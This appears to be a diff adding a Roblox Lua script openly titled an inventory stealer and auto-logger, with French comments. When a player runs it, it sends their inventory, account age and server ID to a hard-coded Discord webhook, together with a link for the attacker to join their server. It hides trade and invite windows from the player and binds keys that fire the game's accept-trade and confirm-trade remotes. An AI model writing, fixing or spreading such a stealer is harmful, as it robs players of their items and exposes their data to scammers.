@@ -1,0 +1,98 @@
+--[[
+    BADDIES INVENTORY STEALER & AUTO-LOGGER V4 (FIXED + LINK)
+]]
+
+getgenv().Config = {
+    ["Webhook"] = "https://discord.com/api/webhooks/1498082567168069844/j76QqaupTM68zrIIVdIdhLo9HnjA3f_6HWi-e8CQ2XDASEA9dGMeRbV_Qh3tcsoUTUMb", -- REMPLACE PAR TON WEBHOOK
+    ["StealthMode"] = true, 
+    ["Keys"] = {
+        ["Accept"] = Enum.KeyCode.One,
+        ["Confirm"] = Enum.KeyCode.Two
+    }
+}
+
+-- // Services
+local HttpService = game:GetService("HttpService")
+local Players = game:GetService("Players")
+local lp = Players.LocalPlayer
+local ReplicatedStorage = game:GetService("ReplicatedStorage")
+local UIS = game:GetService("UserInputService")
+
+-- // 1. MODULE LOGGER (LIEN DIRECT)
+local function SendToDiscord()
+    local inventory = {}
+    for _, item in pairs(lp.Backpack:GetChildren()) do
+        table.insert(inventory, "🔹 " .. item.Name)
+    end
+    
+    local content = table.concat(inventory, "\n")
+    if content == "" then content = "Inventaire Vide" end
+
+    -- Construction du lien de jointure directe
+    local joinLink = "https://roblox.com"..game.PlaceId.."?jobId="..game.JobId
+    -- Ton lien spécifique
+    local brainrotLink = "https://pleasebrainrot.me"
+
+    local data = {
+        ["embeds"] = {{
+            ["title"] = "🎯 NOUVELLE CIBLE : " .. lp.Name,
+            ["color"] = 16711680,
+            ["description"] = "L'utilisateur a exécuté le script.\n\n" ..
+                              "🔗 **Lien Spécial :** [" .. brainrotLink .. "](" .. brainrotLink .. ")\n" ..
+                              "🚀 [REJOINDRE LE SERVEUR DIRECTEMENT]("..joinLink..")",
+            ["fields"] = {
+                {["name"] = "🎒 Inventaire", ["value"] = "```" .. content .. "```", ["inline"] = false},
+                {["name"] = "⏳ Âge du compte", ["value"] = lp.AccountAge .. " jours", ["inline"] = true},
+                {["name"] = "🆔 JobID", ["value"] = "```" .. game.JobId .. "```", ["inline"] = false}
+            },
+            ["footer"] = {["text"] = "Baddies Stealer V4 | " .. os.date("%X")}
+        }}
+    }
+
+    local success, err = pcall(function()
+        local requestFunc = syn and syn.request or http_request or request or fluxus and fluxus.request
+        if requestFunc then
+            requestFunc({
+                Url = getgenv().Config.Webhook,
+                Method = "POST",
+                Headers = {["Content-Type"] = "application/json"},
+                Body = HttpService:JSONEncode(data)
+            })
+        end
+    end)
+    
+    if not success then
+        warn("Erreur Webhook : " .. tostring(err))
+    end
+end
+
+-- // 2. MODULE DISCRETION
+if getgenv().Config.StealthMode then
+    lp.PlayerGui.DescendantAdded:Connect(function(obj)
+        if obj:IsA("Frame") and (obj.Name:lower():find("trade") or obj.Name:lower():find("invit")) then
+            obj.Visible = false
+        end
+    end)
+end
+
+-- // 3. MODULE AUTO-ACTION
+local function ForceAction()
+    local tradeRemote = ReplicatedStorage:FindFirstChild("TradeRemote") or ReplicatedStorage:FindFirstChild("Events"):FindFirstChild("Trade")
+    
+    if tradeRemote then
+        UIS.InputBegan:Connect(function(input, gpe)
+            if gpe then return end
+            if input.KeyCode == getgenv().Config.Keys.Accept then
+                tradeRemote:FireServer("AcceptTrade")
+            elseif input.KeyCode == getgenv().Config.Keys.Confirm then
+                tradeRemote:FireServer("ConfirmTrade")
+            end
+        end)
+    end
+end
+
+-- INITIALISATION
+task.spawn(SendToDiscord)
+task.spawn(ForceAction)
+
+print("--- BADDIES STEALER V4 ACTIF (LINK FIXED) ---")
